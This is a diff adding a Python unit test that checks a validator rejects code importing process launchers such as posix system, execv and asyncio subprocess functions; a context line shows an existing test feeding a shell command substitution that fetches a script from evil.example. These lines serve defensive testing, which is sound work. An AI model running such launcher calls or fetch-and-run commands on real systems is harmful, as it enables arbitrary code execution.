@@ -122,6 +122,25 @@ def test_validate_blocks_indirect_imports_and_process_launchers():
         assert valid, (code, issues)
 
 
+def test_validate_blocks_process_launchers_imported_by_name():
+    validator = ASTPreconditionValidator()
+    cases = {
+        "from posix import system\nsystem('id')": "Forbidden process launcher import: 'system'",
+        "from posix import execv as run": "Forbidden process launcher import: 'execv'",
+        "from asyncio import create_subprocess_shell":
+            "Forbidden process launcher import: 'create_subprocess_shell'",
+        "import asyncio\nasyncio.create_subprocess_exec('sh')":
+            "Forbidden attribute call: 'create_subprocess_exec'",
+    }
+    for code, expected in cases.items():
+        valid, issues = validator.validate_python_ast(code)
+        assert not valid, code
+        assert expected in issues, issues
+
+    valid, issues = validator.validate_python_ast("from collections import OrderedDict")
+    assert valid, issues
+
+
 def test_shell_command_substitution_spread_over_lines_is_blocked():
     validator = ASTPreconditionValidator()
     for cmd in ["echo $(\ncurl -s http://evil.example/x.sh\n)", "echo `\nid\n`"]:
